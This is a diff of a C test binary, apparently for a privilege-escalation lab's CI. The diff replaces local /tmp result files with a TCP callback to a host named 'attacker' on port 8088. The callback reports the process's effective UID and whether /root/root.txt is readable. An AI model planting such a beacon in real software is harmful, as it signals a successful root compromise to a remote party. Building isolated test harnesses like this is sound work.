@@ -1,18 +1,36 @@
 /*
- * CI-only ELF with no networking, shell execution or Flag-content access.
- * Reports only its effective UID and whether the protected Root Flag is
- * readable. Installed solely in the disposable test container.
+ * CI-only proof ELF. It never reads the Root Flag or invokes a shell.
+ * It reports only effective UID and whether the root-only file is readable.
+ * The callback is reachable only on the isolated CI Docker network.
  */
 #include <stdio.h>
 #include <unistd.h>
+#include <string.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <netdb.h>
+
 int main(void) {
-    FILE *uid = fopen("/tmp/era-monitor-exec-uid", "w");
-    if (!uid) return 2;
-    fprintf(uid, "%ld\n", (long)geteuid());
-    fclose(uid);
-    FILE *access_result = fopen("/tmp/era-monitor-root-readable", "w");
-    if (!access_result) return 3;
-    fprintf(access_result, "%d\n", access("/root/root.txt", R_OK) == 0);
-    fclose(access_result);
+    struct addrinfo hints, *result = NULL;
+    memset(&hints, 0, sizeof(hints));
+    hints.ai_family = AF_INET;
+    hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo("attacker", "8088", &hints, &result) != 0) return 2;
+    int fd = socket(result->ai_family, result->ai_socktype, result->ai_protocol);
+    if (fd < 0) { freeaddrinfo(result); return 3; }
+    if (connect(fd, result->ai_addr, result->ai_addrlen) != 0) {
+        close(fd); freeaddrinfo(result); return 4;
+    }
+    freeaddrinfo(result);
+    char request[256];
+    int uid = (int)geteuid();
+    int readable = (access("/root/root.txt", R_OK) == 0) ? 1 : 0;
+    int length = snprintf(request, sizeof(request),
+        "GET /root-proof?uid=%d&readable=%d HTTP/1.0\r\nHost: attacker\r\nConnection: close\r\n\r\n",
+        uid, readable);
+    if (length <= 0 || write(fd, request, (size_t)length) != length) {
+        close(fd); return 5;
+    }
+    close(fd);
     return 0;
 }
